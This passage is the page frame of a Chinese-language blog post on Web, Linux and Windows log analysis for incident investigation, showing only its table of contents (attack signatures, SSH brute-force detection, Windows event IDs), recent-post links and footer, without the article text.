class="announcement_content">写着玩的，若有问题望指出😲</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#Web-%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90"><span class="toc-number">1.</span> <span class="toc-text">Web 日志分析</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AE%A4%E8%AF%86-web-%E6%97%A5%E5%BF%97"><span class="toc-number">1.1.</span> <span class="toc-text">认识 web 日志</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E7%B1%BB%E5%9E%8B"><span class="toc-number">1.1.1.</span> <span class="toc-text">日志类型</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E5%AD%97%E6%AE%B5%E6%8B%86%E8%A7%A3%EF%BC%88%E4%BB%A5-Nginx-%E9%BB%98%E8%AE%A4%E6%97%A5%E5%BF%97%E4%B8%BA%E4%BE%8B%EF%BC%89"><span class="toc-number">1.1.2.</span> <span class="toc-text">核心字段拆解（以 Nginx 默认日志为例）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AF%86%E5%88%AB%E6%94%BB%E5%87%BB%E7%89%B9%E5%BE%81"><span class="toc-number">1.2.</span> <span class="toc-text">识别攻击特征</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%87%AA%E5%8A%A8%E5%8C%96%E6%89%AB%E6%8F%8F%E5%99%A8%E7%89%B9%E5%BE%81"><span class="toc-number">1.2.1.</span> <span class="toc-text">自动化扫描器特征</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Web-%E6%BC%8F%E6%B4%9E%E6%94%BB%E5%87%BB%E7%89%B9%E5%BE%81%EF%BC%88%E9%87%8D%E7%82%B9%E7%9C%8B-URL-%E5%8F%82%E6%95%B0%E5%92%8C-POST-Body%EF%BC%89"><span class="toc-number">1.2.2.</span> <span class="toc-text">Web 漏洞攻击特征（重点看 URL 参数和 POST Body）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Webshell-%E8%AE%BF%E9%97%AE%E7%89%B9%E5%BE%81"><span class="toc-number">1.2.3.</span> <span class="toc-text">Webshell 访问特征</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E5%A4%84%E7%90%86%E6%8A%80%E5%B7%A7%EF%BC%88Linux-%E6%AD%A3%E5%88%99%EF%BC%89"><span class="toc-number">1.3.</span> <span class="toc-text">日志处理技巧（Linux  + 正则）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%B8%B8%E7%94%A8%E5%88%86%E6%9E%90%E5%B7%A5%E5%85%B7%EF%BC%9A"><span class="toc-number">1.3.1.</span> <span class="toc-text">常用分析工具：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%9F%BA%E7%A1%80%E8%BF%87%E6%BB%A4%E4%B8%8E%E7%BB%9F%E8%AE%A1"><span class="toc-number">1.3.2.</span> <span class="toc-text">基础过滤与统计</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%BF%9B%E9%98%B6%E6%8E%92%E6%9F%A5"><span class="toc-number">1.3.3.</span> <span class="toc-text">进阶排查</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Apache-%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90%E6%8A%80%E5%B7%A7%EF%BC%9A"><span class="toc-number">1.3.4.</span> <span class="toc-text">Apache 日志分析技巧：</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Web-%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90%E6%A1%88%E4%BE%8B"><span class="toc-number">2.</span> <span class="toc-text">Web 日志分析案例</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E7%BB%93%E6%9E%84%E4%B8%8E%E8%AF%B4%E6%98%8E"><span class="toc-number">2.1.</span> <span class="toc-text">文件结构与说明</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%AF%B4%E6%98%8E%EF%BC%9A"><span class="toc-number">2.1.1.</span> <span class="toc-text">说明：</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%91%BD%E4%BB%A4%E6%B5%8B%E8%AF%95"><span class="toc-number">2.2.</span> <span class="toc-text">命令测试</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9F%BA%E7%A1%80%E5%B7%A5%E5%85%B7%E8%AF%B4%E6%98%8E"><span class="toc-number">2.3.</span> <span class="toc-text">基础工具说明</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#access-log-%E5%9F%BA%E7%A1%80%E5%91%BD%E4%BB%A4"><span class="toc-number">2.4.</span> <span class="toc-text">access.log 基础命令</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#solr-log-%E5%9F%BA%E7%A1%80%E5%91%BD%E4%BB%A4"><span class="toc-number">2.5.</span> <span class="toc-text">solr.log 基础命令</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%B7%A8%E6%BA%90%E5%85%B3%E8%81%94"><span class="toc-number">2.6.</span> <span class="toc-text">跨源关联</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Linux-%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90"><span class="toc-number">3.</span> <span class="toc-text">Linux 日志分析</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E6%97%A5%E5%BF%97%E6%96%87%E4%BB%B6%E4%BD%8D%E7%BD%AE"><span class="toc-number">3.1.</span> <span class="toc-text">核心日志文件位置</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%A1%A8%E6%A0%BC%E5%B1%95%E7%A4%BA%EF%BC%9A"><span class="toc-number">3.1.1.</span> <span class="toc-text">表格展示：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%8D%E5%90%8C%E7%B3%BB%E7%BB%9F%E7%9A%84%E4%B8%8D%E5%90%8C%E6%96%87%E4%BB%B6%E4%BD%8D%E7%BD%AE%EF%BC%9A"><span class="toc-number">3.1.2.</span> <span class="toc-text">不同系统的不同文件位置：</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90%E5%91%BD%E4%BB%A4"><span class="toc-number">3.2.</span> <span class="toc-text">日志分析命令</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%B7%A5%E5%85%B7%E5%9F%BA%E7%A1%80%E8%AF%B4%E6%98%8E-%E5%8F%82%E6%95%B0"><span class="toc-number">3.2.1.</span> <span class="toc-text">工具基础说明 + 参数</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BE%8B%E4%B8%80%EF%BC%9A%E6%89%BE%E5%87%BA%E7%88%86%E7%A0%B4%E6%88%91-SSH-%E7%9A%84%E6%94%BB%E5%87%BB%E8%80%85-IP%EF%BC%8C%E5%B9%B6%E6%8C%89%E6%AC%A1%E6%95%B0%E6%8E%92%E5%BA%8F"><span class="toc-number">3.2.2.</span> <span class="toc-text">例一：找出爆破我 SSH 的攻击者 IP，并按次数排序</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BE%8B%E4%BA%8C%EF%BC%9A%E6%9F%A5%E7%9C%8B%E6%9C%89%E6%B2%A1%E6%9C%89%E4%BA%BA%E6%88%90%E5%8A%9F%E7%99%BB%E5%BD%95%E4%BA%86%E7%B3%BB%E7%BB%9F%EF%BC%88%E9%87%8D%E7%82%B9%E7%9C%8B%E7%99%BB%E5%BD%95%E6%97%B6%E9%97%B4%E5%92%8C%E6%9D%A5%E6%BA%90-IP%EF%BC%89"><span class="toc-number">3.2.3.</span> <span class="toc-text">例二：查看有没有人成功登录了系统（重点看登录时间和来源 IP）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BE%8B%E4%B8%89%EF%BC%9A%E6%8E%92%E6%9F%A5%E6%98%AF%E5%90%A6%E6%9C%89%E5%BC%82%E5%B8%B8%E7%94%A8%E6%88%B7%E7%9A%84%E5%88%9B%E5%BB%BA"><span class="toc-number">3.2.4.</span> <span class="toc-text">例三：排查是否有异常用户的创建</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E5%9C%BA%E6%99%AF%E4%B8%8E%E6%97%A5%E5%BF%97%E7%89%B9%E5%BE%81"><span class="toc-number">3.3.</span> <span class="toc-text">攻击场景与日志特征</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#SSH-%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3"><span class="toc-number">3.3.1.</span> <span class="toc-text">SSH 暴力破解</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%BC%82%E5%B8%B8%E6%8F%90%E6%9D%83"><span class="toc-number">3.3.2.</span> <span class="toc-text">异常提权</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%81%B6%E6%84%8F%E6%8C%81%E4%B9%85%E5%8C%96-%E5%AE%9A%E6%97%B6%E4%BB%BB%E5%8A%A1"><span class="toc-number">3.3.3.</span> <span class="toc-text">恶意持久化 (定时任务)</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Windows-%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90"><span class="toc-number">4.</span> <span class="toc-text">Windows 日志分析</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E6%97%A5%E5%BF%97%E5%88%86%E7%B1%BB%E4%B8%8E%E6%96%87%E4%BB%B6%E4%BD%8D%E7%BD%AE"><span class="toc-number">4.1.</span> <span class="toc-text">核心日志分类与文件位置</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%89%E5%85%A8%E6%97%A5%E5%BF%97-Security-evtx"><span class="toc-number">4.1.1.</span> <span class="toc-text">安全日志 (Security.evtx)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%B3%BB%E7%BB%9F%E6%97%A5%E5%BF%97-System-evtx"><span class="toc-number">4.1.2.</span> <span class="toc-text">系统日志 (System.evtx)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%BA%94%E7%94%A8%E6%97%A5%E5%BF%97-Application-evtx"><span class="toc-number">4.1.3.</span> <span class="toc-text">应用日志 (Application.evtx)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#PowerShell-%E6%97%A5%E5%BF%97"><span class="toc-number">4.1.4.</span> <span class="toc-text">PowerShell 日志</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%A1%E6%A0%B8%E7%AD%96%E7%95%A5%E4%B8%8E%E4%BA%8B%E4%BB%B6%E6%9F%A5%E7%9C%8B%E5%99%A8"><span class="toc-number">4.2.</span> <span class="toc-text">审核策略与事件查看器</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%A1%E6%A0%B8%E7%AD%96%E7%95%A5"><span class="toc-number">4.2.1.</span> <span class="toc-text">审核策略</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BA%8B%E4%BB%B6%E6%9F%A5%E7%9C%8B%E5%99%A8%EF%BC%88%E6%9F%A5%E7%9C%8B%E7%B3%BB%E7%BB%9F%E6%97%A5%E5%BF%97%E6%96%B9%E6%B3%95%EF%BC%89"><span class="toc-number">4.2.2.</span> <span class="toc-text">事件查看器（查看系统日志方法）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B8%B8%E8%A7%81%E7%9A%84Windows%E4%BA%8B%E4%BB%B6ID"><span class="toc-number">4.3.</span> <span class="toc-text">常见的Windows事件ID</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%94%A8%E6%88%B7%E6%93%8D%E4%BD%9C%E4%BA%8B%E4%BB%B6id"><span class="toc-number">4.3.1.</span> <span class="toc-text">用户操作事件id</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%99%BB%E5%BD%95%E6%88%90%E5%8A%9F%E4%BA%8B%E4%BB%B6%E7%B1%BB%E5%9E%8B"><span class="toc-number">4.3.2.</span> <span class="toc-text">登录成功事件类型</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%9E%E4%BE%8B%E6%8E%92%E6%9F%A5"><span class="toc-number">4.4.</span> <span class="toc-text">实例排查</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%9E%E6%88%98%E6%8E%92%E6%9F%A5%E5%91%BD%E4%BB%A4%E4%B8%8E%E5%B7%A5%E5%85%B7"><span class="toc-number">4.5.</span> <span class="toc-text">实战排查命令与工具</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B7%A5%E5%85%B7"><span class="toc-number">4.6.</span> <span class="toc-text">工具</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Log-Parser"><span class="toc-number">4.6.1.</span> <span class="toc-text">Log Parser</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#LogParser-Lizard"><span class="toc-number">4.6.2.</span> <span class="toc-text">LogParser Lizard</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#Event-Log-Explorer"><span class="toc-number">4.6.2.1.</span> <span class="toc-text">Event Log Explorer</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#PS%EF%BC%9ASyslog-%E5%92%8C-Windows-Event-Log"><span class="toc-number">5.</span> <span class="toc-text">PS：Syslog 和 Windows Event Log</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83%EF%BC%9A"><span class="toc-number">6.</span> <span class="toc-text">参考：</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/LogAnalysis/" title="Web、Linux、Windows日志分析汇总学习">Web、Linux、Windows日志分析汇总学习</a><time datetime="2026-12-10T09:37:25.001Z" title="发表于 2026-12-10 17:37:25">2026-12-10</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/waf/" title="WAF、IDS/IPS、EDR、SIEM的基本工作原理学习">WAF、IDS/IPS、EDR、SIEM的基本工作原理学习</a><time datetime="2026-12-09T06:04:44.500Z" title="发表于 2026-12-09 14:04:44">2026-12-09</time></div></div></div></div></div></div></main><footer id="footer" style="background: transparent;"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2024 - 2026 By Teaaa</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.1.260810</a></span></div><div class="footer_custom_text">navy~</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.1.260810"></script><script src="/js/main.js?v=5.7.1.260810"></script><div class="js-pjax"></div><script defer="defer" id="fluttering_ribbon" mobile="true" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-fluttering-ribbon.min.js"></script><script id="canvas_nest" defer="defer" color="220,100,40" opacity="0.7" zIndex="-1" count="99" mobile="false" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-nest.min.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.7.1.260810"></script></div></div></body></html>
